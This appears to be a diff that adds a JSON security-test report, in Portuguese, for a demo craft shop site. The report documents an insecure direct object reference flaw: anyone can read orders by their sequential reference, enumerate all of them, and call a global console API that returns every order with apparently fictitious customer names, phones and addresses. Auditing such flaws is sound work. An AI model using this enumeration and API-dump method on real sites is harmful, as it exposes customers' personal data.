@@ -1,0 +1,153 @@
+{
+  "attack": "idor-order-enumeration",
+  "findings": [
+    {
+      "id": "F4.1",
+      "title": "Encomenda alheia visível sem autenticação (IDOR)",
+      "detail": "GET /encomenda.html?ref=KC-2026-0054 devolve o nome, morada, código postal, telefone, email e total da cliente Sofia Nunes, sem qualquer sessão.",
+      "evidence": {
+        "url": "/encomenda.html?ref=KC-2026-0054",
+        "renderedTitle": "KC-2026-0054 — Kikau’s Retrosaria",
+        "containsCustomerName": true,
+        "containsAddress": true,
+        "containsPhone": true,
+        "containsEmail": true,
+        "excerpt": "Obrigada, Sofia.A encomenda KC-2026-0054 foi registada. Enviamos a confirmação para sofia.nunes@exemplo.pt.Este é um site de demonstração: nenhum pagamento foi cobrado.ENCOMENDAKC-2026-005430/11/2026Em preparaçãoPagamento: Pago · Transferência bancáriaBotões d"
+      }
+    },
+    {
+      "id": "F4.2",
+      "title": "Enumerar TODAS as encomendas em segundos",
+      "detail": "Com refs sequenciais (KC-2026-0001 a KC-2026-0054) um script percorre-as todas: 54 encomendas, 12 clientes distintos, com 12 telefones e 12 moradas completas.",
+      "evidence": {
+        "refsPattern": "KC-2026-0001 … KC-2026-0054",
+        "ordersHarvested": 54,
+        "uniqueCustomers": 12,
+        "uniquePhones": 12,
+        "uniqueAddresses": 12,
+        "sample": [
+          {
+            "ref": "KC-2026-0001",
+            "date": "2026-07-05",
+            "total": 43.6,
+            "customer": {
+              "name": "Carla Dias",
+              "email": "carla.dias@exemplo.pt",
+              "phone": "962 884 170",
+              "address": "Beco das Flores 6",
+              "postal": "3800-333",
+              "city": "Aveiro"
+            }
+          },
+          {
+            "ref": "KC-2026-0002",
+            "date": "2026-07-06",
+            "total": 14.1,
+            "customer": {
+              "name": "Tiago Alves",
+              "email": "tiago.alves@exemplo.pt",
+              "phone": "938 220 415",
+              "address": "Rua Nova 45",
+              "postal": "3050-221",
+              "city": "Mealhada"
+            }
+          },
+          {
+            "ref": "KC-2026-0003",
+            "date": "2026-07-07",
+            "total": 52.6,
+            "customer": {
+              "name": "Miguel Rocha",
+              "email": "miguel.rocha@exemplo.pt",
+              "phone": "936 775 012",
+              "address": "Avenida da Liberdade 88",
+              "postal": "3810-140",
+              "city": "Aveiro"
+            }
+          }
+        ]
+      }
+    },
+    {
+      "id": "F4.3",
+      "title": "API global devolve a lista completa de encomendas a qualquer visitante",
+      "detail": "window.Kikaus.orders.list() devolve todas as encomendas e os dados pessoais dos clientes a qualquer página, sem sessão. Nem é preciso enumerar refs.",
+      "evidence": {
+        "call": "Kikaus.orders.list() // consola, sem login",
+        "returned": 54,
+        "firstCustomer": {
+          "name": "Sofia Nunes",
+          "email": "sofia.nunes@exemplo.pt",
+          "phone": "925 630 187"
+        }
+      }
+    }
+  ],
+  "totalOrders": 54,
+  "directAccess": {
+    "url": "/encomenda.html?ref=KC-2026-0054",
+    "renderedTitle": "KC-2026-0054 — Kikau’s Retrosaria",
+    "containsCustomerName": true,
+    "containsAddress": true,
+    "containsPhone": true,
+    "containsEmail": true,
+    "excerpt": "Obrigada, Sofia.A encomenda KC-2026-0054 foi registada. Enviamos a confirmação para sofia.nunes@exemplo.pt.Este é um site de demonstração: nenhum pagamento foi cobrado.ENCOMENDAKC-2026-005430/11/2026Em preparaçãoPagamento: Pago · Transferência bancáriaBotões d"
+  },
+  "enumeration": {
+    "refsPattern": "KC-2026-0001 … KC-2026-0054",
+    "ordersHarvested": 54,
+    "uniqueCustomers": 12,
+    "uniquePhones": 12,
+    "uniqueAddresses": 12,
+    "sample": [
+      {
+        "ref": "KC-2026-0001",
+        "date": "2026-07-05",
+        "total": 43.6,
+        "customer": {
+          "name": "Carla Dias",
+          "email": "carla.dias@exemplo.pt",
+          "phone": "962 884 170",
+          "address": "Beco das Flores 6",
+          "postal": "3800-333",
+          "city": "Aveiro"
+        }
+      },
+      {
+        "ref": "KC-2026-0002",
+        "date": "2026-07-06",
+        "total": 14.1,
+        "customer": {
+          "name": "Tiago Alves",
+          "email": "tiago.alves@exemplo.pt",
+          "phone": "938 220 415",
+          "address": "Rua Nova 45",
+          "postal": "3050-221",
+          "city": "Mealhada"
+        }
+      },
+      {
+        "ref": "KC-2026-0003",
+        "date": "2026-07-07",
+        "total": 52.6,
+        "customer": {
+          "name": "Miguel Rocha",
+          "email": "miguel.rocha@exemplo.pt",
+          "phone": "936 775 012",
+          "address": "Avenida da Liberdade 88",
+          "postal": "3810-140",
+          "city": "Aveiro"
+        }
+      }
+    ]
+  },
+  "globalApiDump": {
+    "call": "Kikaus.orders.list() // consola, sem login",
+    "returned": 54,
+    "firstCustomer": {
+      "name": "Sofia Nunes",
+      "email": "sofia.nunes@exemplo.pt",
+      "phone": "925 630 187"
+    }
+  }
+}
